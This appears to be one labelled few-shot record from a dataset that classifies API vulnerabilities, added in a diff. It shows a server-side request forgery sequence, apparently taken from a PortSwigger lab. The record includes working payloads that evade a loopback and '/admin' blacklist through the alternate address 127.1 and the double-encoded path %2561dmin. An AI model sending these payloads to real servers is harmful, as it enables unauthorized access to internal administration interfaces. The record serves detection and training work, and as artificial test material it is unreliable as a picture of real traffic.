@@ -1,0 +1,26 @@
+{
+  "id": "api7_pos_02",
+  "split": "fewshot",
+  "type": "positive",
+  "target_category": "API7:2023-SSRF",
+  "variant": "blacklist_bypass_ip_and_keyword_encoding",
+  "origin": "portswigger/manual",
+  "evidence_level": "confirmed",
+  "input": {
+    "request_sequence": [
+      {"step": "baseline", "request": "POST /product/stock",
+       "body": {"stockApi": "http://stock.weliketoshop.net:8080/product/stock/check?productId=2&storeId=2"},
+       "response_excerpt": {"body_summary": "normal stock check result for the product"}},
+      {"step": "probe", "request": "POST /product/stock", "body": {"stockApi": "http://127.0.0.1/"},
+       "response_excerpt": {"body_summary": "request blocked by the server's internal-host filter"}},
+      {"step": "probe", "request": "POST /product/stock", "body": {"stockApi": "http://127.1/"},
+       "response_excerpt": {"body_summary": "request succeeds; 127.1 is not recognised by the filter as a loopback address"}},
+      {"step": "probe", "request": "POST /product/stock", "body": {"stockApi": "http://127.1/admin"},
+       "response_excerpt": {"body_summary": "request blocked again; the filter separately matches the literal path /admin"}},
+      {"step": "probe", "request": "POST /product/stock", "body": {"stockApi": "http://127.1/%2561dmin"},
+       "response_excerpt": {"body_summary": "administration interface HTML returned; the double-URL-encoded 'a' (%2561) is decoded into 'admin' only after the filter check"}}
+    ]
+  },
+  "rationale": "A blacklist that blocks '127.0.0.1', 'localhost' and the literal path '/admin' is bypassed using the alternate loopback form 127.1 and double URL encoding of the blocked keyword, showing the server still forwards the request once the filter is evaded.",
+  "label": {"vulnerable": true, "category": "API7:2023-SSRF", "cwe_id": "CWE-918"}
+}
